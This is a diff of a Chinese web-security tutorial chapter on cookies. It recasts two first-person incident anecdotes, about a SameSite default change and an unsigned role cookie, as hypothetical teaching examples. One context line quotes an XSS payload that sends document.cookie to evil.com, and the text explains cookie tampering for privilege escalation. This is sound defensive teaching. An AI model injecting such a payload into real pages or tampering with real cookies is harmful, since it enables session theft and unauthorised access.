@@ -305,7 +305,7 @@
         </section>
 
         <div class="warning">
-          <p><strong>踩坑故事</strong>：2020年Chrome 80发布后，我们收到大量用户反馈"突然无法登录了"。排查发现：我们后端设置的Cookie没有明确指定SameSite属性，Chrome自动把它当作SameSite=Lax处理了。而我们的登录流程依赖一个第三方OAuth弹窗——弹窗是跨域的，所以Cookie发不过去。修复方案是在Cookie上显式设置 <code>SameSite=None; Secure</code>，让弹窗流程能正常传递Cookie。这次事故让我们团队深刻认识到：浏览器厂商的默认行为变化，真的能一夜之间搞崩你的系统。</p>
+          <p><strong>踩坑设想（教学示意）</strong>：设想一个依赖第三方 OAuth 弹窗登录的系统，后端设置的 Cookie 没有显式声明 <code>SameSite</code>。浏览器厂商一旦把「未声明」的默认值从 <code>None</code> 收紧为 <code>Lax</code>，跨域弹窗里发起的请求就不再携带这个 Cookie，登录流程会在不报错的情况下静默失效。修复方向是在 Cookie 上显式设置 <code>SameSite=None; Secure</code>，并确认站点已启用 HTTPS。结论：<strong>依赖浏览器默认值的代码，其行为会随浏览器版本漂移</strong>，关键属性要显式声明。</p>
         </div>
 
         <h2>10.3 Session机制</h2>
@@ -393,7 +393,7 @@ fetch('https://evil.com/steal?cookie=' + document.cookie);</code></pre>
         </ul>
 
         <div class="warning">
-          <p><strong>踩坑故事</strong>：早期做一个企业管理系统，用Cookie直接存储了用户的角色信息（"role=admin"），想着每次请求直接读Cookie不用查数据库。结果被安全测试发现——攻击者只要手动修改Cookie里的role为admin，马上拥有管理员权限。因为没有签名，服务器完全信任了客户端数据。正确的做法是：Cookie里只存Session ID，角色信息存在服务器端的Session里，或者对Cookie内容做签名验证。那次的教训就是——永远不要信任客户端的输入，包括Cookie。</p>
+          <p><strong>踩坑设想（教学示意）</strong>：设想某个系统为了省一次数据库查询，把用户角色直接写进 Cookie（<code>role=admin</code>）且不做签名。那么任何人只要用开发者工具把 <code>role</code> 改成 <code>admin</code>，服务器就会照单全收——因为它把客户端提供的值当成了可信状态。正确做法是：Cookie 里只放不可推导含义的 Session ID，角色信息保存在服务器端，或对 Cookie 内容做签名校验。结论：<strong>永远不要信任客户端的输入，包括 Cookie</strong>。</p>
         </div>
 
         <p>好了，第十章的内容就到这里。Cookie是HTTP从无状态走向"能记住你是谁"的关键机制，但它诞生于一个还不太注重安全的时代，所以我们需要现代的SameSite、HttpOnly、Secure等属性来弥补它的先天不足。下一章我们进入<strong>HTTP认证（Authentication）</strong>——在Cookie之外，HTTP协议还提供了哪些认证方式？Basic、Digest、Bearer Token、API Key……各有各的适用场景。</p>
